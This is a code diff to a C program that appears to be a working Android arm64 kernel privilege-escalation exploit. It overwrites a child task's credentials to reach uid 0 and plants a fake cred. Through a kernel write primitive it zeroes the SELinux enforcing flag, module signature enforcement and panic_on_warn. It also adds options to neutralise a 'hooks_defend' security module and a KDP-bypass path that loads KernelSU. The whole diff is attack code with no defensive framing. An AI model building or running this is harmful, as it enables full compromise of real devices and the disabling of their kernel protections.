+            logf("[+] KSU_LOADED\n");
+            logf("[+] done; KDP pipe carrier page held until reboot (expected)\n");
+            report_verdict(0);
+            for (;;) pause();
+        }
+        logf("[-] kdp: handoff did not complete (summary=%d enforce=%d "
+             "module=%d)\n", summary, kdp_enforce_is_one(),
+             kdp_module_loaded());
+        report_verdict(2);
+        for (;;) pause();
+    }
+}
+
 static unsigned long long leak_cred(unsigned char *raw,
                                     pid_t *out_pid, int *out_go, int *out_st,
                                     int shell_mode,
@@ -5441,7 +6483,7 @@ static unsigned long long leak_cred(unsigned char *raw,
                 _exit(126);
             {
                 const char *cmode = shell_mode ? "shell" : (g_fake_stage ? "fake" : "verify");
-                char *av[9];
+                char *av[16];
                 char warg[16] = "";
                 int n = 0;
                 char *const ep[] = {(char *)"PATH=/system/bin:/system/xbin", NULL};
@@ -5451,6 +6493,24 @@ static unsigned long long leak_cred(unsigned char *raw,
                 {
                     av[n++] = (char *)"--profile";
                     av[n++] = (char *)g_profile_path;
+                }
+                if (g_guard_neutralise)
+                {
+                    if (g_guard_neutralise_auto)
+                        av[n++] = (char *)(g_guard_neutralise_tp
+                                               ? "--guard-neutralise-tp=auto"
+                                               : "--guard-neutralise=auto");
+                    else
+                    {
+                        av[n++] = (char *)"--guard-neutralise";
+                        if (g_guard_neutralise_tp)
+                            av[n++] = (char *)"--guard-neutralise-tp";
+                    }
+                    if (g_guard_helper_dir[0])
+                    {
+                        av[n++] = (char *)"--guard-helper-dir";
+                        av[n++] = g_guard_helper_dir;
+                    }
                 }
                 av[n++] = (char *)"wait";
                 av[n++] = (char *)cmode;
@@ -5569,6 +6629,20 @@ static unsigned long long leak_cred(unsigned char *raw,
     return 0;
 }
 
+/* --- guard neutralisation driver adapters -------------------------------- */
+
+static void timer_guard_log(void *opaque, const char *line)
+{
+    (void)opaque;
+    logf("%s\n", line);
+}
+
+static int timer_guard_write_zero(void *ctx, uint64_t addr, const char *what)
+{
+    return stage_write((unsigned long long)addr, 0, what,
+                       (unsigned char *)ctx, NULL, NULL, NULL) == 0 ? 0 : -1;
+}
+
 static int wait_child_main(const char *mode, int wake_fd, int start_cpu)
 {
     struct child_report rep;
@@ -5576,6 +6650,13 @@ static int wait_child_main(const char *mode, int wake_fd, int start_cpu)
     struct child_hello hello;
     int exec_cpu = start_cpu;
     volatile unsigned *wake = NULL;
+    /* The parent's vr.ko clear zeroes this task's thread_info.flags word,
+     * which on arm64 also clears TIF_TAGGED_ADDR (bit 26).  This process's
+     * heap carries Scudo-tagged pointers on a tagged-address/MTE device, so
+     * every later syscall with a heap buffer fails access_ok() with EFAULT
+     * unless the ABI is restored after the release (measured: guard child
+     * reading /sys/kernel/btf/vmlinux).  Save it while it is still set. */
+    const long tagged_addr = vrko_tagged_addr_save();
 
     /* The leak child was pinned to the victim CPU for the exec's cred
      * allocation; with the spin wake it is re-pinned off the trigger's CPUs
@@ -5628,6 +6709,10 @@ static int wait_child_main(const char *mode, int wake_fd, int start_cpu)
     }
     else if (read(3, &ch, 1) != 1)
         _exit(131);
+    /* The parent's vr.ko clear has landed by now; re-enable the tagged-address
+     * ABI before any buffer-bearing syscall.  Only bit 26 is set: tag A and
+     * the syscall-tracepoint bit stay clear. */
+    vrko_tagged_addr_restore(tagged_addr);
     /*
      * The fake path verifies the parent's
      * uid repair before it commits to the worker.  The repair is an
@@ -5664,13 +6749,34 @@ static int wait_child_main(const char *mode, int wake_fd, int start_cpu)
                 _exit(131);
             round++;
         }
-        close(3);
         if (rep.uid != 0)
         {
+            close(3);
+            close(4);
             logf("[-] child uid is not 0 after %d round(s): cred write did "
                  "not land\n", round + 1);
             _exit(3);
         }
+        if (g_guard_neutralise)
+        {
+            struct guard_driver_child_config gc;
+
+            memset(&gc, 0, sizeof gc);
+            gc.module_name = "hooks_defend";
+            gc.options = g_guard_neutralise_tp ? HD_OPT_TRACEPOINT_SYS_EXIT
+                                               : HD_OPT_NONE;
+            gc.auto_mode = g_guard_neutralise_auto;
+            gc.helper_dir = g_guard_helper_dir[0] ? g_guard_helper_dir : NULL;
+            gc.log = timer_guard_log;
+            if (guard_driver_child_run(4, 3, &gc) != 0)
+            {
+                logf("[-] guard: neutralisation failed; not running worker\n");
+                close(3);
+                close(4);
+                _exit(5);
+            }
+        }
+        close(3);
         close(4);
         {
             char *const envp[] = {
@@ -5987,6 +7093,7 @@ int main(int argc, char **argv)
     const char *profile_path = NULL;
     const char *tuning_path = NULL;
     const char *vr_tag_clear = NULL;
+    int verdict_stderr = 0;
     const char *mode;
     /* The CPU this process started on: for the leak child this is the CPU
      * the execve (and its cred allocation) ran on, sampled before any
@@ -5995,6 +7102,12 @@ int main(int argc, char **argv)
     const int start_cpu = sched_getcpu();
 
     setvbuf(stdout, NULL, _IONBF, 0);
+    {
+        const char *hd = getenv("GHOSTLOCK_GUARD_HELPER_DIR");
+
+        if (hd && hd[0])
+            snprintf(g_guard_helper_dir, sizeof g_guard_helper_dir, "%s", hd);
+    }
     /* A broken pipe (the arm timeout path, a closed spray socket) must not
      * kill a helper thread. */
     signal(SIGPIPE, SIG_IGN);
@@ -6074,6 +7187,100 @@ int main(int argc, char **argv)
             argi++;
             continue;
         }
+        if (!strcmp(argv[argi], "--guard-neutralise"))
+        {
+            g_guard_neutralise = 1;
+            g_guard_neutralise_auto = 0;
+            argi++;
+            continue;
+        }
+        if (!strncmp(argv[argi], "--guard-neutralise=", 19))
+        {
+            const char *m = argv[argi] + 19;
+
+            if (!strcmp(m, "on") || !strcmp(m, "1"))
+            {
+                g_guard_neutralise = 1;
+                g_guard_neutralise_auto = 0;
+            }
+            else if (!strcmp(m, "off") || !strcmp(m, "0"))
+            {
+                g_guard_neutralise = 0;
+                g_guard_neutralise_auto = 0;
+            }
+            else if (!strcmp(m, "auto"))
+            {
+                g_guard_neutralise = 1;
+                g_guard_neutralise_auto = 1;
+            }
+            else
+            {
+                fprintf(stderr, "[-] --guard-neutralise expects auto|on|off "
+                        "(got %s)\n", m);
+                return 1;
+            }
+            argi++;
+            continue;
+        }
+        if (!strcmp(argv[argi], "--guard-helper-dir") && argi + 1 < argc)
+        {
+            snprintf(g_guard_helper_dir, sizeof g_guard_helper_dir, "%s",
+                     argv[argi + 1]);
+            argi += 2;
+            continue;
+        }
+        if (!strncmp(argv[argi], "--guard-helper-dir=", 19))
+        {
+            snprintf(g_guard_helper_dir, sizeof g_guard_helper_dir, "%s",
+                     argv[argi] + 19);
+            argi++;
+            continue;
+        }
+        if (!strcmp(argv[argi], "--guard-neutralise-tp"))
+        {
+            g_guard_neutralise = 1;
+            g_guard_neutralise_auto = 0;
+            g_guard_neutralise_tp = 1;
+            argi++;
+            continue;
+        }
+        if (!strncmp(argv[argi], "--guard-neutralise-tp=", 22))
+        {
+            const char *m = argv[argi] + 22;
+
+            if (!strcmp(m, "auto"))
+            {
+                g_guard_neutralise = 1;
+                g_guard_neutralise_auto = 1;
+                g_guard_neutralise_tp = 1;
+            }
+            else if (!strcmp(m, "on") || !strcmp(m, "1"))
+            {
+                g_guard_neutralise = 1;
+                g_guard_neutralise_auto = 0;
+                g_guard_neutralise_tp = 1;
+            }
+            else if (!strcmp(m, "off") || !strcmp(m, "0"))
+            {
+                g_guard_neutralise = 0;
+                g_guard_neutralise_auto = 0;
+                g_guard_neutralise_tp = 0;
+            }
+            else
+            {
+                fprintf(stderr, "[-] --guard-neutralise-tp expects "
+                        "auto|on|off (got %s)\n", m);
+                return 1;
+            }
+            argi++;
+            continue;
+        }
+        if (!strcmp(argv[argi], "--verdict-stderr"))
+        {
+            verdict_stderr = 1;
+            argi++;
+            continue;
+        }
         break;
     }
     /* One preference feeds both binaries: the app passes the flag, a CLI run
@@ -6082,6 +7289,7 @@ int main(int argc, char **argv)
         vr_tag_clear = getenv("GHOSTLOCK_VRKO_TAG_CLEAR");
     g_vrko_mode = vrko_mode_parse(vr_tag_clear);
     mode = argi < argc ? argv[argi] : "";
+    g_verdict_stderr = verdict_stderr;
     /* This process becomes the parked holder after a hit; protect its
      * lifetime before anything is planted (a startup-time action, outside
      * the copy/walk window).  `wait` is this binary re-exec'd as the leak
@@ -6141,9 +7349,14 @@ int main(int argc, char **argv)
              g_page_gfp_size, g_timer_node_off);
         logf("[+] profile %s (fake constants %s)\n", profile_path,
              profile.has_fake ? "present" : "absent");
+        if (profile.has_cred)
+            logf("[+] cred layout: security@%u sid@%u blob@%u\n",
+                 g_cred.security_offset, g_cred.sid_offset,
+                 g_cred.security_blob);
         g_selinux_enforcing_off = profile.selinux_enforcing_off;
         g_selinux_initialized_off = profile.selinux_initialized_off;
         g_sig_enforce = profile.sig_enforce;
+        g_kptr_restrict = profile.kptr_restrict;
     }
     else
     {
@@ -6192,6 +7405,30 @@ int main(int argc, char **argv)
         ids_only = 1;
     if (!strcmp(mode, "fake"))
         g_fake_stage = 1;
+    if (!strcmp(mode, "kdp"))
+        g_kdp_stage = 1;
+
+    /* --guard-neutralise=auto resolves once in the parent (the shell-domain
+     * process that can read /proc/modules and the guard's sysfs attributes);
+     * the child inherits the resolved on/off flag via argv.  The common
+     * parent gate is endgame-neutral; an armed guard requires the fake endgame
+     * (the only one with a rooted guard child) and fails closed elsewhere
+     * below instead of being silently skipped. */
+    {
+        const int guard_stage_mode =
+                g_guard_neutralise_auto
+                        ? GUARD_STAGE_MODE_AUTO
+                        : (g_guard_neutralise ? GUARD_STAGE_MODE_ON
+                                              : GUARD_STAGE_MODE_OFF);
+        const int guard_en = guard_stage_parent_resolve(
+                guard_stage_mode, "hooks_defend", mode, timer_guard_log, NULL);
+
+        if (guard_en < 0)
+            return 1;
+        g_guard_neutralise = guard_en > 0;
+        g_guard_neutralise_auto =
+                g_guard_neutralise && guard_stage_mode == GUARD_STAGE_MODE_AUTO;
+    }
 
     if (have_profile)
     {
@@ -6229,6 +7466,8 @@ int main(int argc, char **argv)
         return 4;
     }
     logf("[+] pid=%d cpu=%d (victim)\n", getpid(), g_cpus.victim);
+    trace_slide_scope_begin(&g_trace_scope);
+    (void) atexit(trace_scope_teardown);
     trace_buffer_prepare();
     enable_events();
     kick_rss();
@@ -6246,6 +7485,21 @@ int main(int argc, char **argv)
         return 1;
     }
     prefill_timers(PREFILL_TIMERS);
+
+    /* The plant's spray socket pool and its per-CPU trace fds must exist
+     * before the first plant. The KDP-safe mode plants directly, skipping
+     * the credential leak entirely. */
+    ensure_pool();
+    ensure_raw();
+    if (g_guard_neutralise && !g_fake_stage)
+    {
+        logf("[-] guard: active guard requires the fake endgame; %s has no "
+             "rooted guard child\n",
+             mode[0] ? mode : "(default)");
+        return 1;
+    }
+    if (g_kdp_stage)
+        return kdp_main(&profile, raw);
 
     pid_t C = -1;
     int go_fd = -1, st_fd = -1;
@@ -6268,8 +7522,6 @@ int main(int argc, char **argv)
     }
     if (g_fake_stage)
         write_ksu_script();
-    ensure_pool();
-    ensure_raw();
 
     unsigned long long fake_cred_a = 0; /* the verified-repair target */
 
@@ -6282,10 +7534,29 @@ int main(int argc, char **argv)
         if (vrko_clear_child(raw, release))
             park_forever("vr.ko tag clear failed");
         memset(&r, 0, sizeof(r));
-        for (int a = 0; a < 3 && !r.ok; a++)
         {
-            logf("[+] plant attempt %d/3\n", a + 1);
-            run_plant(R + CRED_UID_OFF, 1, 0, &r, raw);
+            struct timer_timing last = {0};
+            int last_miss = 0;
+
+            for (int a = 0; a < 3 && !r.ok; a++)
+            {
+                logf("[+] plant attempt %d/3\n", a + 1);
+                run_plant(R + CRED_UID_OFF, 1, 0, &r, raw);
+                if (!r.ok && r.retry && r.timing_miss)
+                {
+                    last = r.timing;
+                    last_miss = 1;
+                    if (r.timing.hold_unreturned)
+                        break;
+                    (void)timing_after_reject(&r, NULL, NULL);
+                }
+                else if (!r.ok)
+                {
+                    last_miss = 0;
+                }
+            }
+            if (!r.ok && last_miss)
+                log_timing_terminal(&last);
         }
         if (!r.ok)
             park_forever("no successful plant");
@@ -6313,7 +7584,7 @@ int main(int argc, char **argv)
          * irrelevant for the fork/exec handoff.
          */
         if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
-                        raw, &fc))
+                        raw, &fc, NULL, NULL))
             park_forever("fake cred write failed");
         if (!g_slide)
             park_forever("no KASLR slide");
@@ -6337,7 +7608,7 @@ int main(int argc, char **argv)
                  g_selinux_enforcing_off, g_selinux_initialized_off);
             for (int a = 0; a < 3 && !sel_ok; a++)
             {
-                if (stage_write(st, 3, "selinux_ptr", raw, NULL))
+                if (stage_write(st, 3, "selinux_ptr", raw, NULL, probe_enforce_off, NULL))
                 {
                     /* Every plant in this round drew an even-initialized page
                      * (byte 2 of the page-derived pointer): a fresh round of
@@ -6374,7 +7645,8 @@ int main(int argc, char **argv)
                 for (int a = 0; a < 3 && !sig_ok; a++)
                 {
                     if (stage_write(SIG_ENFORCE_STATIC + g_slide, 0,
-                                    "sig_enforce", raw, NULL))
+                                    "sig_enforce", raw, NULL,
+                                    probe_sig_enforce_off, NULL))
                         break;
                     sig_ok = read_sig_enforce_quiet() == 0;
                     if (!sig_ok)
@@ -6398,7 +7670,8 @@ int main(int argc, char **argv)
             for (int a = 0; a < 3 && !p_ok; a++)
             {
                 if (stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
-                                "panic_on_warn", raw, NULL))
+                                "panic_on_warn", raw, NULL,
+                                probe_panic_on_warn_off, NULL))
                     break;
                 p_ok = read_panic_on_warn() == 0;
                 if (!p_ok)
@@ -6426,7 +7699,8 @@ int main(int argc, char **argv)
                 tries = atoi(tv);
             for (int t = 0; t < tries; t++)
             {
-                if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
+                if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL, NULL,
+                            NULL))
                     park_forever("fake uid fix failed");
             }
         }
@@ -6492,17 +7766,34 @@ int main(int argc, char **argv)
 
                 memset(&r, 0, sizeof(r));
                 if (stage_write(g_child_task + OFF_TASK_CRED, 2,
-                                "fake_cred_retry", raw, &r))
+                                "fake_cred_retry", raw, &r, NULL, NULL))
                     break;
                 fake_cred_a = r.A;
                 logf("[+] fake cred retry A=%#llx\n", fake_cred_a);
             }
             if (stage_write(fake_cred_a + CRED_UID_OFF, 0,
-                            "fake_uid_retry", raw, NULL))
+                            "fake_uid_retry", raw, NULL, NULL, NULL))
                 break;
             if (write(go_fd, "A", 1) != 1)
                 break;
             round++;
+        }
+        if (g_guard_neutralise)
+        {
+            struct guard_driver_parent_config pc;
+            struct kernel_write_primitive prim;
+
+            memset(&pc, 0, sizeof pc);
+            pc.kptr_restrict = g_kptr_restrict;
+            pc.slide = g_slide;
+            pc.log = timer_guard_log;
+            prim.ctx = raw;
+            prim.write_zero = timer_guard_write_zero;
+            logf("[+] guard: parent handshake start\n");
+            if (guard_driver_parent_run(st_fd, go_fd, &pc, &prim) != 0)
+                logf("[-] guard: parent handshake failed (continuing to wait)\n");
+            else
+                logf("[+] guard: parent handshake complete\n");
         }
         close(go_fd);
         close(st_fd);
@@ -6609,6 +7900,7 @@ int main(int argc, char **argv)
          * fake-cred SID is checked as u:r:kernel:s0); the parent runs in the
          * shell domain, so it reports the authoritative state instead. */
         logf("[+] stage tail: enforce=%d\n", read_enforce_quiet());
+        dump_handoff_log();
     }
     /* A failed child must not print the hit marker: the parked process holds
      * the page either way, but the app reads "fake cred page held" as a hit
